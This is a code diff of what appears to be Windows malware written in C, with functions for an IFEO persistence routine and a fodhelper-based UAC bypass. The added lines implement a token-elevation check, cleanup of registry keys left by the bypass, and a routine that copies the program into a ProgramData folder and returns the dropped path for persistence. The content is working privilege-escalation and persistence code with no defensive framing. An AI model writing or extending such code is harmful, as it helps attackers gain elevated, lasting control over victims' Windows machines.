@@ -352,7 +352,7 @@ static void _persist_ifeo(const WCHAR* home) {
 #pragma comment(lib, "shlwapi")
 
 BOOL _is_elevated(void) {
-    return IsUserAnAdmin() != FALSE;
+    HANDLE t = 0; if (!OpenProcessToken(GetCurrentProcess(), TOKEN_QUERY, &t)) return 0; TOKEN_ELEVATION e; DWORD n = 0; BOOL r = 0; if (GetTokenInformation(t, TokenElevation, &e, sizeof(e), &n)) r = e.TokenIsElevated != 0; CloseHandle(t); return r;
 }
 
 void _fodhelper_stage(const WCHAR* self, const WCHAR* args) {
@@ -386,9 +386,25 @@ void _fodhelper_clean(void) {
         lstrcatW(kp, cls[i]);
         lstrcatW(kp, suf[i]);
         SHDeleteKeyW(HKEY_CURRENT_USER, kp);
+        { WCHAR kc[256]; lstrcpyW(kc, L"SOFTWARE\\Classes\\"); lstrcatW(kc, cls[i]); HKEY k2; if (RegOpenKeyExW(HKEY_CURRENT_USER, kc, 0, KEY_SET_VALUE, &k2) == ERROR_SUCCESS) { RegDeleteValueW(k2, L"URL Protocol"); RegCloseKey(k2); } }
     }
 }
 
+
+const WCHAR* _persist_path(void) {
+    static WCHAR p[1024];
+    if (p[0]) return p;
+    WCHAR pd[MAX_PATH];
+    if (GetEnvironmentVariableW(L"ProgramData", pd, MAX_PATH)) {
+        lstrcatW(pd, L"\\"); lstrcatW(pd, ID_SVC);
+        _copy_self_to(pd);
+        lstrcpyW(p, pd); lstrcatW(p, L"\\"); lstrcatW(p, ID_DROP);
+        for (int i = 0; i < 20 && GetFileAttributesW(p) == INVALID_FILE_ATTRIBUTES; i++) Sleep(50);
+        if (GetFileAttributesW(p) != INVALID_FILE_ATTRIBUTES) return p;
+    }
+    GetModuleFileNameW(0, p, 1024);
+    return p;
+}
 
 void _install_persistence() {
     WCHAR pd[MAX_PATH];
